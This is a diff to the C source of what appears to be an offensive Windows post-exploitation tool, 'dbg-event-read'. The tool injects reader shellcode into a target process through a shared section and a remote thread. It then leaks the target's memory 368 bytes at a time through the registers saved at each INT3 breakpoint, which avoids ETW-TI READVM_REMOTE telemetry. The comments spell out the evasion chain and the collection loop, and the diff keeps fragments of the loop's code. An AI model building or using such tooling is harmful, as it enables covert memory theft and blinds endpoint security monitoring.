@@ -1,16 +1,18 @@
 /*
- * dbg-event-read -- Debug exception CONTEXT delivery as ETW-TI-free
- *                   data exfiltration channel.
+ * dbg-event-read -- Cross-process memory read through the register
+ *                   state saved at each breakpoint, with no
+ *                   READVM_REMOTE ETW-TI event.
  *
  * Novel primitive chain (2 undocumented behaviors):
  *
- *   1. When a thread hits an INT3 breakpoint, the kernel captures the
- *      full register state into a KTRAP_FRAME.  DbgkForwardException
- *      builds a DBGKM_APIMSG containing the CONTEXT (all GPRs +
- *      XMM0-XMM15) from the kernel trap frame into the debug event
- *      message.  This path does NOT go through MmCopyVirtualMemory
- *      or any ETW-TI instrumented function, so NO READVM_REMOTE
- *      event fires.
+ *   1. When a thread hits an INT3 breakpoint, the kernel saves the
+ *      register state on the kernel stack (volatile registers in a
+ *      KTRAP_FRAME, non-volatile registers in a KEXCEPTION_FRAME).
+ *      DbgkForwardException builds a DBGKM_APIMSG that carries only
+ *      the exception record; the message holds no register values.
+ *      The debugger reads the saved registers with NtGetContextThread.
+ *      This path does NOT go through MmCopyVirtualMemory or
+ *      NtReadVirtualMemory, so NO READVM_REMOTE event fires.
  *
  *   2. When NtDebugContinue is called with DBG_CONTINUE after
  *      EXCEPTION_BREAKPOINT, the thread resumes at the instruction
@@ -21,7 +23,8 @@
  * The shellcode executes a loop: each iteration loads 368 bytes from
  * the target address (14 GPRs x 8 bytes + 16 XMM registers x 16
  * bytes) into registers, then executes INT3.  The debugger receives
- * the CONTEXT via NtWaitForDebugEvent, extracts 368 bytes from
+ * the breakpoint event via NtWaitForDebugEvent, reads the saved
+ * registers with NtGetContextThread, extracts 368 bytes from the
  * register fields, calls NtDebugContinue to resume.  Repeats until
  * all data is exfiltrated.  The entire data flow generates zero
  * READVM_REMOTE events.
@@ -405,7 +408,7 @@ static void bof_zero(volatile BYTE *dst, SIZE_T n)
  * The shellcode performs an infinite loop:
  *   1. Load 14 GPRs (rax,rbx,rcx,rdx,rsi,rdi,r8-r15) from [rbp]
  *   2. Load 16 XMM registers (xmm0-xmm15) from [rbp+0x70]
- *   3. INT3 (delivers CONTEXT to debugger)
+ *   3. INT3 (breakpoint; debugger reads saved registers via NtGetContextThread)
  *   4. Advance rbp by CHUNK_SIZE (0x170 = 368)
  *   5. Goto 1
  *
@@ -600,7 +603,7 @@ static void extract_chunk(const DE_CONTEXT *ctx, BYTE *out)
  * 4. Create shared section, map local (RW) + remote (RX)
  * 5. Write patched reader shellcode to local mapping
  * 6. Create remote thread at remote mapping
- * 7. Debug event collection loop: wait -> extract CONTEXT -> continue
+ * 7. Debug event collection loop: wait -> get context -> extract -> continue
  * 8. Cleanup: terminate thread, detach, unmap, close handles
  * ====================================================================== */
 
@@ -683,10 +686,9 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
             goto cleanup;
         }
 
-        /* DbgIdle: no more pending events.  On Build 29728+ the kernel
-         * may deliver idle instead of the initial breakpoint.  No valid
-         * CLIENT_ID accompanies this state so NtDebugContinue must not
-         * be called. */
+        /* DbgIdle: no more pending events.  No valid CLIENT_ID
+         * accompanies this state, so NtDebugContinue must not be
+         * called. */
         if (wsc.NewState == DE_DbgIdle)
             break;
 
@@ -817,9 +819,10 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
     }
 
     /* ---- Data collection loop ----
-     * Wait for debug events from the reader thread.  Each INT3 delivers
-     * a CONTEXT with 368 bytes of target data encoded in the register
-     * fields.  No READVM_REMOTE ETW-TI event fires. */
+     * Wait for debug events from the reader thread.  Each INT3 is a
+     * breakpoint event; the 368 bytes of target data are read from the
+     * saved registers with NtGetContextThread.  No READVM_REMOTE ETW-TI
+     * event fires. */
     chunks_needed = (byte_count + CHUNK_SIZE - 1) / CHUNK_SIZE;
     timeout.QuadPart = -100000000LL; /* 10 second timeout per event */
 
@@ -853,9 +856,8 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
                     /* Verify this INT3 is from our reader shellcode.
                      * Initial breakpoints (process-attach, thread-start)
                      * fire from ntdll!DbgBreakPoint, outside the shared
-                     * section mapping.  On Build 29728+ the kernel may
-                     * not deliver initial breakpoints at all, so we
-                     * identify our data by address instead of counting. */
+                     * section mapping, so we identify our data by the
+                     * breakpoint address instead of counting events. */
                     {
                         PVOID ea = wsc.StateInfo.Exception.ExceptionRecord.ExceptionAddress;
                         if ((ULONG_PTR)ea < (ULONG_PTR)remote_map ||
@@ -870,8 +872,10 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
 
                     /* Data delivery INT3 from our shellcode.
                      * NtGetContextThread on the debug-suspended thread
-                     * reads from KTRAP_FRAME, not MmCopyVirtualMemory,
-                     * so no READVM_REMOTE ETW-TI event fires. */
+                     * reads the saved register state (KTRAP_FRAME and
+                     * KEXCEPTION_FRAME), not target memory through
+                     * NtReadVirtualMemory, so no READVM_REMOTE ETW-TI
+                     * event fires. */
                     {
                         DE_CONTEXT dc;
                         NTSTATUS gst;
